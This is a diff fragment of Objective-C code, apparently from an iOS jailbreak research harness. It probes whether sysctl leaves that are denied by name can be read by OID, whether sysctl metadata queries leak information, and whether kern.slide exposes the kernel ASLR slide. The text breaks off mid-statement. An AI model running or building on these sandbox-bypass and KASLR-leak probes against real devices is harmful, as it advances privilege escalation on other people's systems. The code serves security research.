+        NSString *e89_verdict = @"NO_BYPASS";
+
+        NSString *e89_hdr1 = @"JB89-E: === READ DENIED LEAVES BY OID INSTEAD OF BY NAME ===";
+        NSString *e89_hdr2 = @"JB89-E: EXPECTED TO FAIL. sysctl_root() rebuilds the dotted name for by-OID";
+        NSString *e89_hdr3 = @"JB89-E: requests and feeds it to mac_system_check_sysctlbyname(). Same hook.";
+        NSString *e89_hdr4 = @"JB89-E: A denial below is the ANSWER, not a bug. The live question is whether";
+        NSString *e89_hdr5 = @"JB89-E: the meta nodes {0,4} oidfmt and {0,5} oiddescr leak type/width/descr.";
+        NSString *e89_hdr6 = @"JB89-E: cols: resolve | nameRT | byname | read(oid) | size | oidfmt | descr";
+        NSString *e89_hdr7 = @"JB89-E: byname is the CONTROL - a bypass needs oid=OK AND name=DENIED.";
+        e89_emit_hot(e89_hdr1); e89_emit_hot(e89_hdr2); e89_emit_hot(e89_hdr3);
+        e89_emit_hot(e89_hdr4); e89_emit_hot(e89_hdr5); e89_emit_hot(e89_hdr6);
+        e89_emit_hot(e89_hdr7);
+
+        for (int e89_i = 0; e89_i < (int)e89_NTARGETS; e89_i++) {
+          @autoreleasepool {
+            if (isr_stopped()) { e89_stoppedEarly = 1; break; }   // house rule 7
+
+            NSString *e89_nm = [NSString stringWithUTF8String:e89_names[e89_i]];
+            if (!e89_nm) { e89_nm = @"<bad-name>"; }
+            NSMutableDictionary *e89_row = [NSMutableDictionary dictionary];
+            e89_row[@"name"] = e89_nm;
+
+            // ---- step 1: re-resolve the OID at runtime -------------------------------
+            // sysctlnametomib() is {0,3} CTL_SYSCTL_NAME2OID, the one meta node JB88 proved
+            // reachable on this device while {0,2} NEXT was EPERM on its very first call.
+            int e89_mib[CTL_MAXNAME];
+            size_t e89_mibn = (size_t)CTL_MAXNAME;      // ELEMENTS on entry AND on exit
+            memset(e89_mib, 0, sizeof(e89_mib));
+            errno = 0;
+            e89_tries++;
+            int e89_mrc = sysctlnametomib(e89_names[e89_i], e89_mib, &e89_mibn);
+            int e89_merr = (e89_mrc == 0) ? 0 : errno;
+
+            int e89_useOid[e89_OIDSLOTS];
+            unsigned int e89_useLen = 0;
+            int e89_resolved = 0;
+            memset(e89_useOid, 0, sizeof(e89_useOid));
+
+            if (e89_mrc == 0 && e89_mibn > 0 && e89_mibn <= (size_t)CTL_MAXNAME) {
+                e89_ok++;
+                e89_resolved = 1;
+                for (size_t e89_j = 0; e89_j < e89_mibn; e89_j++) {
+                    e89_useOid[e89_j] = e89_mib[e89_j];
+                }
+                e89_useLen = (unsigned int)e89_mibn;
+            } else {
+                if (e89_merr == EPERM || e89_merr == EACCES) { e89_denied++; }
+                e89_resolveFails++;
+                for (int e89_j = 0; e89_j < e89_expLen[e89_i] && e89_j < (int)e89_MAXEXP; e89_j++) {
+                    e89_useOid[e89_j] = e89_expOid[e89_i][e89_j];
+                }
+                e89_useLen = (unsigned int)e89_expLen[e89_i];
+            }
+
+            NSString *e89_gotDot = e89_dot(e89_useOid, e89_useLen);
+            NSString *e89_expDot = e89_dot(e89_expOid[e89_i], (unsigned int)e89_expLen[e89_i]);
+            int e89_oidMatch = (e89_resolved &&
+                                e89_useLen == (unsigned int)e89_expLen[e89_i] &&
+                                memcmp(e89_useOid, e89_expOid[e89_i],
+                                       (size_t)e89_expLen[e89_i] * sizeof(int)) == 0) ? 1 : 0;
+            if (e89_resolved && !e89_oidMatch) { e89_oidMismatches++; }
+            e89_row[@"oid_used"]     = e89_gotDot;
+            e89_row[@"oid_expected"] = e89_expDot;
+            e89_row[@"oid_resolved"] = e89_resolved ? @YES : @NO;
+
+            if (e89_resolved && e89_oidMatch) {
+                e89_emit([NSString stringWithFormat:@"JB89-E: %@ | resolve OK oid=%@ MATCHES JB88", e89_nm, e89_gotDot]);
+            } else if (e89_resolved) {
+                e89_emit_hot([NSString stringWithFormat:@"JB89-E: %@ | resolve OK oid=%@ DIFFERS from JB88 %@ - using resolved", e89_nm, e89_gotDot, e89_expDot]);
+            } else {
+                e89_emit([NSString stringWithFormat:@"JB89-E: %@ | resolve FAIL rc=%d errno=%d (%s) - FALLING BACK to hardcoded %@", e89_nm, e89_mrc, e89_merr, strerror(e89_merr), e89_expDot]);
+            }
+
+            // AUDIT FIX A1#6: sysctl() rejects namelen < 2 AND namelen > CTL_MAXNAME with
+            // EINVAL. Checking only the upper bound would let a one-component resolve produce
+            // a structural EINVAL that the table renders identically to a sandbox denial.
+            int e89_oidUsable = (e89_useLen >= 2u && e89_useLen <= (unsigned int)CTL_MAXNAME) ? 1 : 0;
+            if (!e89_oidUsable) {
+                e89_badOidLen++;
+                e89_row[@"oid_usable"] = @NO;
+                e89_emit([NSString stringWithFormat:@"JB89-E: %@ | by-OID reads SKIPPED: oidlen=%u outside sysctl()'s 2..%d - EINVAL would read as a denial", e89_nm, e89_useLen, (int)CTL_MAXNAME]);
+            }
+
+            // Every meta query spends 2 ints on its {0,N} prefix, so the deepest OID the meta
+            // nodes can address is CTL_MAXNAME - 2. Checked rather than assumed: a silent
+            // EINVAL here would masquerade as a denial in the table below. The meta namelen is
+            // useLen + 2, so the "< 2" floor is satisfied automatically.
+            int e89_metaFits = ((e89_useLen >= 1u) && ((e89_useLen + 2u) <= (unsigned int)CTL_MAXNAME)) ? 1 : 0;
+            if (!e89_metaFits) {
+                e89_emit([NSString stringWithFormat:@"JB89-E: %@ | meta queries SKIPPED: oidlen=%u + 2 outside 2..%d", e89_nm, e89_useLen, (int)CTL_MAXNAME]);
+            }
+
+            int e89_qOid[e89_OIDSLOTS];
+
+            // ---- step 2: {0,1} CTL_SYSCTL_NAME, OID -> dotted name -------------------
+            // AUDIT FIX A2#4: moved AHEAD of the reads, because it does two jobs and both are
+            // needed first.
+            // (a) It is the CONTROL for the TRANSPORT: sysctl_root hands the MAC hook
+            //     "sysctl.name.<oid>" for this query, NOT the target's own name. If NAME
+            //     answers while the leaf read is denied, the by-OID front door itself is open
+            //     and the denial is specifically the name-based hook firing on the
+            //     reconstructed target name - the exact mechanism this vector tests. If NAME
+            //     is EPERM everywhere, the profile denies the sysctl.* meta subtree wholesale
+            //     and this vector's negative is uninformative rather than conclusive.
+            // (b) It VERIFIES OID ATTRIBUTION. A stale hardcoded fallback OID points at some
+            //     other leaf, whose bytes would otherwise be printed under this name and fed
+            //     to the slide scan.
+            char e89_nameBuf[e89_METABUF];
+            int e89_oidVerified = 0;
+            if (e89_metaFits) {
+                memset(e89_qOid, 0, sizeof(e89_qOid));
+                e89_qOid[0] = (int)e89_CTL_SYSCTL;
+                e89_qOid[1] = (int)e89_META_NAME;
+                memcpy(e89_qOid + 2, e89_useOid, (size_t)e89_useLen * sizeof(int));
+                memset(e89_nameBuf, 0, sizeof(e89_nameBuf));
+                size_t e89_nameLen = sizeof(e89_nameBuf);   // RE-INIT before EVERY call
+                errno = 0;
+                e89_tries++;
+                int e89_nrc = sysctl(e89_qOid, e89_useLen + 2u, e89_nameBuf, &e89_nameLen, NULL, 0);
+                int e89_nerr = (e89_nrc == 0) ? 0 : errno;
+                if (e89_nameLen > sizeof(e89_nameBuf)) { e89_nameLen = sizeof(e89_nameBuf); }
+                if (e89_nrc == 0) {
+                    e89_ok++;
+                    e89_nameOk++;
+                    e89_nameBuf[sizeof(e89_nameBuf) - 1] = 0;
+                    e89_oidVerified = (strcmp(e89_nameBuf, e89_names[e89_i]) == 0) ? 1 : 0;
+                    NSString *e89_back = [NSString stringWithUTF8String:e89_nameBuf];
+                    if (!e89_back) { e89_back = @"<non-utf8>"; }
+                    e89_row[@"name_roundtrip"] = e89_back;
+                    e89_row[@"name_len"]       = @((unsigned long long)e89_nameLen);
+                    e89_row[@"oid_verified"]   = e89_oidVerified ? @YES : @NO;
+                    if (e89_oidVerified) {
+                        e89_emit_hot([NSString stringWithFormat:@"JB89-E: %@ | nameRT RETURNED \"%@\" (%lu bytes) MATCHES - meta path OPEN, oid attribution verified", e89_nm, e89_back, (unsigned long)e89_nameLen]);
+                    } else {
+                        e89_emit_hot([NSString stringWithFormat:@"JB89-E: %@ | nameRT RETURNED \"%@\" (%lu bytes) which is NOT this target - oid %@ names a DIFFERENT leaf", e89_nm, e89_back, (unsigned long)e89_nameLen, e89_gotDot]);
+                    }
+                } else {
+                    if (e89_nerr == EPERM || e89_nerr == EACCES) { e89_denied++; }
+                    e89_row[@"name_rc"]    = @(e89_nrc);
+                    e89_row[@"name_errno"] = @(e89_nerr);
+                    e89_emit([NSString stringWithFormat:@"JB89-E: %@ | nameRT rc=%d errno=%d (%s)", e89_nm, e89_nrc, e89_nerr, strerror(e89_nerr)]);
+                }
+            }
+
+            // Attribution is trustworthy if the KERNEL gave us the OID (name2oid) or if the
+            // round-trip named this exact leaf. Neither => the bytes below cannot be pinned to
+            // this name and must not be counted as anything.
+            int e89_trusted = (e89_resolved || e89_oidVerified) ? 1 : 0;
+            if (e89_oidVerified && !e89_resolved) {
+                e89_emit_hot([NSString stringWithFormat:@"JB89-E: %@ | fallback oid %@ CONFIRMED by name round-trip", e89_nm, e89_gotDot]);
+            }
+            if (!e89_trusted) {
+                e89_unverified++;
+                e89_row[@"attribution"] = @"UNVERIFIED";
+                e89_emit_hot([NSString stringWithFormat:@"JB89-E: %@ | ATTRIBUTION UNVERIFIED: resolve failed and nameRT did not confirm oid %@ - rows below are NOT counted", e89_nm, e89_gotDot]);
+            }
+
+            // ---- step 3: THE CONTROL - the SAME leaf read BY NAME, in THIS run -------
+            // AUDIT FIX A1#1 / A2#1. Without this the vector is unfalsifiable: "by-OID worked"
+            // and "this leaf was never restricted" are indistinguishable. sysctlbyname() is
+            // SDK-declared in <sys/sysctl.h> as
+            // int sysctlbyname(const char *, void *, size_t *, void *, size_t) - not variadic,
+            // called directly, newp NULL and newlen 0 like every other call here. A separate
+            // buffer from the by-OID read, so neither can be mistaken for the other.
+            unsigned char e89_bnBuf[e89_VALBUF];
+            memset(e89_bnBuf, 0, sizeof(e89_bnBuf));
+            size_t e89_bnLen = sizeof(e89_bnBuf);       // RE-INIT before EVERY call
+            errno = 0;
+            e89_tries++;
+            int e89_bnrc = sysctlbyname(e89_names[e89_i], e89_bnBuf, &e89_bnLen, NULL, 0);
+            int e89_bnerr = (e89_bnrc == 0) ? 0 : errno;
+            if (e89_bnLen > sizeof(e89_bnBuf)) { e89_bnLen = sizeof(e89_bnBuf); }
+            int e89_nameDenied = (e89_bnrc != 0 && (e89_bnerr == EPERM || e89_bnerr == EACCES)) ? 1 : 0;
+            if (e89_bnrc == 0) {
+                e89_ok++;
+                e89_byNameOk++;
+                e89_row[@"byname_rc"]  = @0;
+                e89_row[@"byname_len"] = @((unsigned long long)e89_bnLen);
+                e89_row[@"byname_hex"] = e89_hex(e89_bnBuf, e89_bnLen, 0);
+                e89_emit_hot([NSString stringWithFormat:@"JB89-E: %@ | byname rc=0 len=%lu hex=%@ - NOT DENIED BY NAME, no bypass is possible here", e89_nm, (unsigned long)e89_bnLen, e89_hex(e89_bnBuf, e89_bnLen, (size_t)e89_HEXCAP)]);
+            } else {
+                if (e89_nameDenied) { e89_denied++; e89_byNameDenied++; }
+                e89_row[@"byname_rc"]    = @(e89_bnrc);
+                e89_row[@"byname_errno"] = @(e89_bnerr);
+                e89_emit([NSString stringWithFormat:@"JB89-E: %@ | byname rc=%d errno=%d (%s)%@", e89_nm, e89_bnrc, e89_bnerr, strerror(e89_bnerr), e89_nameDenied ? @" DENIED - bypass is testable" : @" (not a denial)"]);
+            }
+
+            // ---- step 4: data read by OID, 1024-byte buffer --------------------------
+            // Declared BEFORE the guard (house rule 3): step 5 and step 7 read these.
+            unsigned char e89_valBuf[e89_VALBUF];
+            memset(e89_valBuf, 0, sizeof(e89_valBuf));
+            int e89_vrc = -1;
+            int e89_verr = EINVAL;
+            int e89_readDenied = 0;
+            size_t e89_valLen = 0;
+            if (e89_oidUsable) {
+                e89_valLen = sizeof(e89_valBuf);        // RE-INIT before EVERY call
+                errno = 0;
+                e89_tries++;
+                e89_vrc = sysctl(e89_useOid, e89_useLen, e89_valBuf, &e89_valLen, NULL, 0);
+                e89_verr = (e89_vrc == 0) ? 0 : errno;
+                if (e89_valLen > sizeof(e89_valBuf)) { e89_valLen = sizeof(e89_valBuf); }  // clamp a kernel-returned length before it indexes
+                e89_readDenied = (e89_vrc != 0 && (e89_verr == EPERM || e89_verr == EACCES)) ? 1 : 0;
+                if (e89_vrc == 0) {
+                    e89_ok++;
+                    // AUDIT FIX A2#3: rc==0 with len==0 is a SUCCESS - the access check PASSED.
+                    // Counted apart from value_bytes so an empty success is never read as a
+                    // failure by a reader scanning only the counters.
+                    if (e89_trusted) { e89_readOk++; }
+                    if (e89_trusted && e89_valLen > 0) { e89_valueBytes++; }
+                    e89_row[@"read_rc"]  = @0;
+                    e89_row[@"read_len"] = @((unsigned long long)e89_valLen);
+                    // AUDIT FIX A1#2: FULL hex in the stored row. The checkpoint JSON is the
+                    // durable record of the only result that would falsify the prediction, and
+                    // kern.bootargs is up to BOOT_LINE_LENGTH (1024) bytes wide.
+                    e89_row[@"read_hex"] = e89_hex(e89_valBuf, e89_valLen, 0);
+                    if (e89_trusted && e89_nameDenied) {
+                        e89_bypass++;
+                        e89_row[@"bypass"] = @YES;
+                        e89_emit_hot([NSString stringWithFormat:@"JB89-E: %@ | read BY-OID SUCCEEDED rc=0 len=%lu WHILE BY-NAME WAS DENIED - REAL BYPASS hex=%@", e89_nm, (unsigned long)e89_valLen, e89_hex(e89_valBuf, e89_valLen, (size_t)e89_HEXCAP)]);
+                    } else if (!e89_trusted) {
+                        e89_emit_hot([NSString stringWithFormat:@"JB89-E: %@ | read rc=0 len=%lu but ATTRIBUTION UNVERIFIED - not counted hex=%@", e89_nm, (unsigned long)e89_valLen, e89_hex(e89_valBuf, e89_valLen, (size_t)e89_HEXCAP)]);
+                    } else {
+                        e89_row[@"bypass"] = @NO;
+                        e89_emit_hot([NSString stringWithFormat:@"JB89-E: %@ | read rc=0 len=%lu NOT A BYPASS (by-name was not denied) hex=%@", e89_nm, (unsigned long)e89_valLen, e89_hex(e89_valBuf, e89_valLen, (size_t)e89_HEXCAP)]);
+                    }
+                } else {
+                    if (e89_readDenied) { e89_denied++; }
+                    e89_row[@"read_rc"]    = @(e89_vrc);
+                    e89_row[@"read_errno"] = @(e89_verr);
+                    e89_emit([NSString stringWithFormat:@"JB89-E: %@ | read   rc=%d errno=%d (%s)", e89_nm, e89_vrc, e89_verr, strerror(e89_verr)]);
+                }
+            } else {
+                e89_row[@"read_skipped"] = @"bad-oidlen";
+            }
+
+            // ---- step 5: size-only query (oldp NULL, oldlen 0) -----------------------
+            // sysctl_old_user() accumulates req->oldidx and returns early when oldptr is NULL,
+            // so this is a different branch from the data copy. On an error other than ENOMEM
+            // the syscall returns before writing oldlenp back, so a length of 0 here means
+            // "denied, nothing learned", NOT "the leaf is empty"; rc and len are both printed
+            // so the two cannot be confused.
+            size_t e89_szLen = 0;                        // RE-INIT before EVERY call
+            int e89_srrc = -1;
+            int e89_serr = EINVAL;
+            if (e89_oidUsable) {
+                errno = 0;
+                e89_tries++;
+                e89_srrc = sysctl(e89_useOid, e89_useLen, NULL, &e89_szLen, NULL, 0);
+                e89_serr = (e89_srrc == 0) ? 0 : errno;
+                if (e89_srrc == 0) {
+                    e89_ok++;
+                    e89_row[@"size_rc"]  = @0;
+                    e89_row[@"size_len"] = @((unsigned long long)e89_szLen);
+                    // AUDIT FIX A2#2: a leak ONLY if the data read was actually DENIED. An
+                    // ENOMEM read followed by a good size is the documented two-call sysctl
+                    // idiom; an ENOENT read (security.mac.sandbox is a handler-less NODE) is an
+                    // absence, not a refusal. Gating on (rc != 0) called both of those a leak.
+                    if (e89_readDenied && e89_trusted) {
+                        e89_sizeLeaks++;
+                        e89_row[@"size_leak"] = @YES;
+                        e89_emit_hot([NSString stringWithFormat:@"JB89-E: %@ | size   SUCCEEDED len=%lu WHILE READ WAS DENIED (EPERM/EACCES) - size-query leak", e89_nm, (unsigned long)e89_szLen]);
+                    } else if (e89_vrc != 0) {
+                        e89_emit_hot([NSString stringWithFormat:@"JB89-E: %@ | size   rc=0 len=%lu while read failed errno=%d (%s) - NOT a denial, not a leak", e89_nm, (unsigned long)e89_szLen, e89_verr, strerror(e89_verr)]);
+                    } else {
+                        e89_emit([NSString stringWithFormat:@"JB89-E: %@ | size   rc=0 len=%lu (read also succeeded)", e89_nm, (unsigned long)e89_szLen]);
+                    }
+                } else {
+                    if (e89_serr == EPERM || e89_serr == EACCES) { e89_denied++; }
+                    e89_row[@"size_rc"]    = @(e89_srrc);
+                    e89_row[@"size_errno"] = @(e89_serr);
+                    e89_emit([NSString stringWithFormat:@"JB89-E: %@ | size   rc=%d errno=%d (%s) len=%lu", e89_nm, e89_srrc, e89_serr, strerror(e89_serr), (unsigned long)e89_szLen]);
+                }
+            } else {
+                e89_row[@"size_skipped"] = @"bad-oidlen";
+            }
+
+            // ---- step 6: {0,4} CTL_SYSCTL_OIDFMT -> oid_kind + fmt -------------------
+            // XNU sysctl_sysctl_oidfmt(): ENOENT if oid_fmt is NULL, else
+            // SYSCTL_OUT(req, &oid->oid_kind, sizeof(oid_kind)) then
+            // SYSCTL_OUT(req, oid->oid_fmt, strlen(oid_fmt)+1). oid_kind is an int, so the
+            // first 4 bytes are the kind word and the NUL-terminated fmt follows. ENOENT here
+            // is a fact about the leaf, not a denial.
+            unsigned char e89_fmtBuf[e89_METABUF];
+            if (e89_metaFits) {
+                memset(e89_qOid, 0, sizeof(e89_qOid));
+                e89_qOid[0] = (int)e89_CTL_SYSCTL;
+                e89_qOid[1] = (int)e89_META_OIDFMT;
+                memcpy(e89_qOid + 2, e89_useOid, (size_t)e89_useLen * sizeof(int));
+                memset(e89_fmtBuf, 0, sizeof(e89_fmtBuf));
+                size_t e89_fmtLen = sizeof(e89_fmtBuf);   // RE-INIT before EVERY call
+                errno = 0;
+                e89_tries++;
+                int e89_frc = sysctl(e89_qOid, e89_useLen + 2u, e89_fmtBuf, &e89_fmtLen, NULL, 0);
+                int e89_ferr = (e89_frc == 0) ? 0 : errno;
+                if (e89_fmtLen > sizeof(e89_fmtBuf)) { e89_fmtLen = sizeof(e89_fmtBuf); }
+                if (e89_frc == 0 && e89_fmtLen >= sizeof(unsigned int)) {
+                    e89_ok++;
+                    e89_fmtOk++;
+                    unsigned int e89_kind = 0;
+                    memcpy(&e89_kind, e89_fmtBuf, sizeof(e89_kind));
+                    e89_fmtBuf[sizeof(e89_fmtBuf) - 1] = 0;
+                    const char *e89_fmtTail = (const char *)(e89_fmtBuf + sizeof(unsigned int));
+                    NSString *e89_fmtStr = [NSString stringWithUTF8String:e89_fmtTail];
+                    if (!e89_fmtStr) { e89_fmtStr = @"<non-utf8>"; }
+                    e89_row[@"oidfmt_kind"] = @(e89_kind);
+                    e89_row[@"oidfmt_type"] = e89_kindStr(e89_kind);
+                    e89_row[@"oidfmt_fmt"]  = e89_fmtStr;
+                    e89_emit_hot([NSString stringWithFormat:@"JB89-E: %@ | oidfmt RETURNED kind=0x%08x %@ fmt=\"%@\" (%lu bytes)", e89_nm, e89_kind, e89_kindStr(e89_kind), e89_fmtStr, (unsigned long)e89_fmtLen]);
+                } else if (e89_frc == 0) {
+                    e89_ok++;
+                    e89_row[@"oidfmt_rc"]    = @0;
+                    e89_row[@"oidfmt_short"] = @((unsigned long long)e89_fmtLen);
+                    // AUDIT FIX A2#5: this is a SUCCESS - it still proves the sysctl.* meta
+                    // subtree is reachable, which is the vector's live hypothesis - so it goes
+                    // on the uncapped channel rather than in with the denials.
+                    e89_emit_hot([NSString stringWithFormat:@"JB89-E: %@ | oidfmt rc=0 but SHORT len=%lu (want >=%lu) - meta path open, kind unparsed", e89_nm, (unsigned long)e89_fmtLen, (unsigned long)sizeof(unsigned int)]);
+                } else {
+                    if (e89_ferr == EPERM || e89_ferr == EACCES) { e89_denied++; }
+                    e89_row[@"oidfmt_rc"]    = @(e89_frc);
+                    e89_row[@"oidfmt_errno"] = @(e89_ferr);
+                    e89_emit([NSString stringWithFormat:@"JB89-E: %@ | oidfmt rc=%d errno=%d (%s)", e89_nm, e89_frc, e89_ferr, strerror(e89_ferr)]);
+                }
+            }
+
+            // ---- step 7: {0,5} CTL_SYSCTL_OIDDESCR -> description --------------------
+            // Same shape; ENOENT means oid_descr was NULL. Most XNU leaves ship "" as the
+            // description, which arrives as exactly 1 byte (the NUL) and is a SUCCESS.
+            unsigned char e89_descBuf[e89_METABUF];
+            if (e89_metaFits) {
+                memset(e89_qOid, 0, sizeof(e89_qOid));
+                e89_qOid[0] = (int)e89_CTL_SYSCTL;
+                e89_qOid[1] = (int)e89_META_DESCR;
+                memcpy(e89_qOid + 2, e89_useOid, (size_t)e89_useLen * sizeof(int));
+                memset(e89_descBuf, 0, sizeof(e89_descBuf));
+                size_t e89_descLen = sizeof(e89_descBuf);   // RE-INIT before EVERY call
+                errno = 0;
+                e89_tries++;
+                int e89_drc = sysctl(e89_qOid, e89_useLen + 2u, e89_descBuf, &e89_descLen, NULL, 0);
+                int e89_derr = (e89_drc == 0) ? 0 : errno;
+                if (e89_descLen > sizeof(e89_descBuf)) { e89_descLen = sizeof(e89_descBuf); }
+                if (e89_drc == 0) {
+                    e89_ok++;
+                    e89_descrOk++;
+                    e89_descBuf[sizeof(e89_descBuf) - 1] = 0;
+                    NSString *e89_descStr = [NSString stringWithUTF8String:(const char *)e89_descBuf];
+                    if (!e89_descStr) { e89_descStr = @"<non-utf8>"; }
+                    e89_row[@"oiddescr"] = e89_descStr;
+                    e89_emit_hot([NSString stringWithFormat:@"JB89-E: %@ | descr  RETURNED \"%@\" (%lu bytes)", e89_nm, e89_descStr, (unsigned long)e89_descLen]);
+                } else {
+                    if (e89_derr == EPERM || e89_derr == EACCES) { e89_denied++; }
+                    e89_row[@"oiddescr_rc"]    = @(e89_drc);
+                    e89_row[@"oiddescr_errno"] = @(e89_derr);
+                    e89_emit([NSString stringWithFormat:@"JB89-E: %@ | descr  rc=%d errno=%d (%s)", e89_nm, e89_drc, e89_derr, strerror(e89_derr)]);
+                }
+            }
+
+            // ---- step 8: kern.slide only - scan any returned bytes as a slide --------
+            // Runs only for index 0 and only when the by-OID read produced bytes. Ground truth
+            // above: this leaf is "vm_kernel_slide ? 1 : 0", 4 bytes, so the honest expectation
+            // is the integer 1 - NOT a plausible slide, and reported as such rather than
+            // dressed up as a hit. Raw hex is logged regardless, as the brief requires.
+            if (e89_i == 0 && e89_vrc == 0 && e89_valLen > 0) {
+                e89_emit_hot([NSString stringWithFormat:@"JB89-E: kern.slide RAW BYTES len=%lu hex=%@", (unsigned long)e89_valLen, e89_hex(e89_valBuf, e89_valLen, (size_t)e89_HEXCAP)]);
+                if (e89_valLen >= sizeof(int32_t)) {
+                    int32_t e89_i32 = 0;
+                    memcpy(&e89_i32, e89_valBuf, sizeof(e89_i32));
+                    e89_row[@"slide_int32"] = @(e89_i32);
+                    e89_emit_hot([NSString stringWithFormat:@"JB89-E: kern.slide as int32 = %d (declared type is CTLTYPE_INT boolean kaslr-on)", (int)e89_i32]);
+                }
+                // uint64 scan at 4-byte stride, every offset that fits.
+                // AUDIT FIX A1#3 + A1#5: HITS stay on the uncapped channel (the JB88 lesson);
+                // MISSES go through the capped channel and are counted, and the loop honours
+                // isr_stopped(). A 1024-byte buffer would otherwise drive 255 uncapped
+                // log()+fsync pairs - the watchdog hazard of house rule 8 - in precisely the
+                // branch this vector exists to reach. Candidates are collected in an ARRAY so
+                // e89_slide_found and the stored evidence cannot disagree.
+                int e89_scanShown = 0, e89_scanHidden = 0;
+                NSMutableArray *e89_cands = [NSMutableArray array];
+                for (size_t e89_off = 0; e89_off + sizeof(uint64_t) <= e89_valLen; e89_off += 4) {
+                    if (isr_stopped()) { e89_stoppedEarly = 1; break; }   // house rule 7
+                    uint64_t e89_u64 = 0;
+                    memcpy(&e89_u64, e89_valBuf + e89_off, sizeof(e89_u64));
+                    int e89_plaus = (e89_u64 != 0 &&
+                                     (e89_u64 % e89_SLIDE_GRANULE) == 0 &&
+                                     e89_u64 < e89_SLIDE_MAX) ? 1 : 0;
+                    if (e89_plaus) {
+                        // Gated like every other counter: an unverified OID must not be able to
+                        // drive the SLIDE_CANDIDATE verdict. The bytes are still logged.
+                        if (e89_trusted) { e89_slide_found++; }
+                        [e89_cands addObject:[NSString stringWithFormat:@"off=%lu 0x%llx", (unsigned long)e89_off, (unsigned long long)e89_u64]];
+                        e89_emit_hot([NSString stringWithFormat:@"JB89-E: kern.slide off=%lu u64=0x%llx PLAUSIBLE SLIDE (multiple of 0x200000, < 0x40000000) trusted=%d", (unsigned long)e89_off, (unsigned long long)e89_u64, e89_trusted]);
+                    } else if (e89_scanShown < (int)e89_SCANCAP) {
+                        e89_scanShown++;
+                        e89_emit([NSString stringWithFormat:@"JB89-E: kern.slide off=%lu u64=0x%llx not a plausible slide", (unsigned long)e89_off, (unsigned long long)e89_u64]);
+                    } else {
+                        e89_scanHidden++;
+                    }
+                }
+                if ([e89_cands count] > 0) { e89_row[@"slide_candidates"] = e89_cands; }
+                if (e89_scanHidden > 0) {
+                    e89_emit([NSString stringWithFormat:@"JB89-E: kern.slide scan: %d further non-matching offsets not printed", e89_scanHidden]);
+                }
+                if (e89_valLen < sizeof(uint64_t)) {
+                    e89_emit_hot([NSString stringWithFormat:@"JB89-E: kern.slide too narrow for a u64 scan (%lu bytes) - consistent with the 4-byte CTLTYPE_INT boolean", (unsigned long)e89_valLen]);
+                }
+            }
+
+            [e89_rows addObject:e89_row];
+            usleep(2000);   // watchdog yield (house rule 8); <=7 syscalls per target
+          }
+        }
+
+        // ---- summary -----------------------------------------------------------------
+        // BY_OID_READ_WORKED now requires the conjunction it names: by-OID returned bytes on a
+        // leaf that THIS run saw refused by name. A by-OID read that by-name also serves is not
+        // a front-door bypass and gets its own, deliberately unexciting verdict - placed above
+        // METADATA_ONLY_AS_PREDICTED (which is near-certain to be true as well, and would
+        // otherwise mask that reads succeeded) and below SIZE_QUERY_LEAK_ONLY (a size answer on
+        // a DENIED leaf is a security fact; a readable leaf is not).
+        if (e89_slide_found > 0)      { e89_verdict = @"SLIDE_CANDIDATE"; }
+        else if (e89_bypass > 0)      { e89_verdict = @"BY_OID_READ_WORKED"; }
+        else if (e89_sizeLeaks > 0)   { e89_verdict = @"SIZE_QUERY_LEAK_ONLY"; }
+        else if (e89_readOk > 0)      { e89_verdict = @"NO_BYPASS_SOME_LEAVES_NEVER_DENIED"; }
+        else if (e89_fmtOk > 0 || e89_descrOk > 0 || e89_nameOk > 0) { e89_verdict = @"METADATA_ONLY_AS_PREDICTED"; }
+        else                          { e89_verdict = @"NO_BYPASS"; }
+
+        results[@"e89_tries"]         = @(e89_tries);
+        results[@"e89_ok"]            = @(e89_ok);
+        results[@"e89_denied"]        = @(e89_denied);
+        results[@"e89_slide_found"]   = @(e89_slide_found);
+        results[@"e89_bypass"]        = @(e89_bypass);
+        results[@"e89_read_ok"]       = @(e89_readOk);
+        results[@"e89_value_bytes"]   = @(e89_valueBytes);
+        results[@"e89_byname_ok"]     = @(e89_byNameOk);
+        results[@"e89_byname_denied"] = @(e89_byNameDenied);
+        results[@"e89_size_leaks"]    = @(e89_sizeLeaks);
+        results[@"e89_oidfmt_ok"]     = @(e89_fmtOk);
+        results[@"e89_oiddescr_ok"]   = @(e89_descrOk);
+        results[@"e89_name_ok"]       = @(e89_nameOk);
+        results[@"e89_unverified"]    = @(e89_unverified);
+        results[@"e89_bad_oidlen"]    = @(e89_badOidLen);
+        results[@"e89_oid_mismatch"]  = @(e89_oidMismatches);
+        results[@"e89_resolve_fail"]  = @(e89_resolveFails);
+        results[@"e89_suppressed"]    = @(e89_suppressed);
+        results[@"e89_stopped"]       = e89_stoppedEarly ? @YES : @NO;
+        results[@"e89_rows"]          = e89_rows;
+        results[@"e89_verdict"]       = e89_verdict;
+
+        NSString *e89_sum1 = [NSString stringWithFormat:@"JB89-E: SUMMARY tries=%d ok=%d denied=%d slide_found=%d", e89_tries, e89_ok, e89_denied, e89_slide_found];
+        NSString *e89_sum2 = [NSString stringWithFormat:@"JB89-E: CONTROL byname_ok=%d byname_denied=%d -> bypass=%d (oid-ok while name-denied)", e89_byNameOk, e89_byNameDenied, e89_bypass];
+        NSString *e89_sum3 = [NSString stringWithFormat:@"JB89-E: read_ok=%d value_bytes=%d size_leaks=%d oidfmt_ok=%d descr_ok=%d nameRT_ok=%d", e89_readOk, e89_valueBytes, e89_sizeLeaks, e89_fmtOk, e89_descrOk, e89_nameOk];
+        NSString *e89_sum4 = [NSString stringWithFormat:@"JB89-E: unverified_oid=%d oid_mismatch=%d resolve_fail=%d bad_oidlen=%d suppressed=%d stopped=%d", e89_unverified, e89_oidMismatches, e89_resolveFails, e89_badOidLen, e89_suppressed, e89_stoppedEarly];
+        NSString *e89_sum5 = [NSString stringWithFormat:@"JB89-E: VERDICT %@", e89_verdict];
+        e89_emit_hot(e89_sum1); e89_emit_hot(e89_sum2); e89_emit_hot(e89_sum3);
+        e89_emit_hot(e89_sum4); e89_emit_hot(e89_sum5);
+        if (e89_byNameDenied == 0) {
+            e89_emit_hot(@"JB89-E: NOTE no target was denied by NAME in this run, so the by-OID");
+            e89_emit_hot(@"JB89-E: question was never actually posed. Any read_ok above is a leaf");
+            e89_emit_hot(@"JB89-E: that is simply not restricted - it is NOT evidence of a bypass.");
+        }
+        if (e89_nameOk == 0) {
+            e89_emit_hot(@"JB89-E: NOTE the sysctl.* meta subtree answered nothing, so the metadata");
+            e89_emit_hot(@"JB89-E: hypothesis was never given a chance and this negative is weak.");
+        }
+        if (e89_slide_found > 0) {
